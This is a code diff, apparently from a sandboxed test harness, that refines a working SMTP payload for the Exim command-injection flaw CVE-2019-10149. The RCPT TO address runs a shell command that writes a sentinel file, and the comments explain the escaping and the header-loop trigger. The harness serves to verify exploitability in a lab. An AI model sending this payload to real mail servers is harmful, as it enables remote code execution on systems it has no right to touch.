@@ -353,13 +353,16 @@ P7_PROBE_SMTP = (b"EHLO p7\r\nMAIL FROM:<a@sovereign.p7>\r\n"
 # domain must be one of exim's local domains. The transaction encodes space,
 # quote and '>' as \x.. expansion escapes (raw quotes/spaces are 501 per runs
 # 50698965618/50701394248). To fit the 128-byte host transaction bound the
-# config lowers received_headers_max to 1 (the published trigger is a
-# quantity, and one header is equally deterministic) and adds the one-byte
-# local domain 'l'.
-P7_EXPLOIT_SMTP = (b"MAIL FROM:<a>\r\n"
-                   rb"RCPT TO:<${run{\x2Fbin\x2Fsh\x20-c\x20\x22id"
-                   rb"\x3E\x2Fscratch\x2Frce-sentinel\x22}}@l>" + b"\r\n"
-                   b"DATA\r\nReceived:x\r\n.\r\n")
+# config lowers received_headers_max to 1 — the receive-phase loop check is
+# received_count > received_headers_max (receive.c), so TWO incoming
+# Received headers reach RECIP_FAIL_LOOP; the DATA carries them — and the
+# config adds the one-byte local domain 'l'. The shell command has no
+# internal spaces, so the ${run} argument split needs no quotes; only '>'
+# is escaped for the SMTP parser.
+P7_EXPLOIT_SMTP = (b"MAIL FROM:<>\r\n"
+                   rb"RCPT TO:<${run{\x2Fbin\x2Fsh\x20-c\x20id"
+                   rb"\x3E\x2Fscratch\x2Frce-sentinel}}@l>" + b"\r\n"
+                   b"DATA\r\nReceived:\r\nReceived:\r\n.\r\n")
 P7_COND = (b"""primary_hostname = sovereign.p7
 domainlist local_domains = @ : localhost : l
 # Received-headers loop counter: 1 makes the CVE-2019-10149 trigger
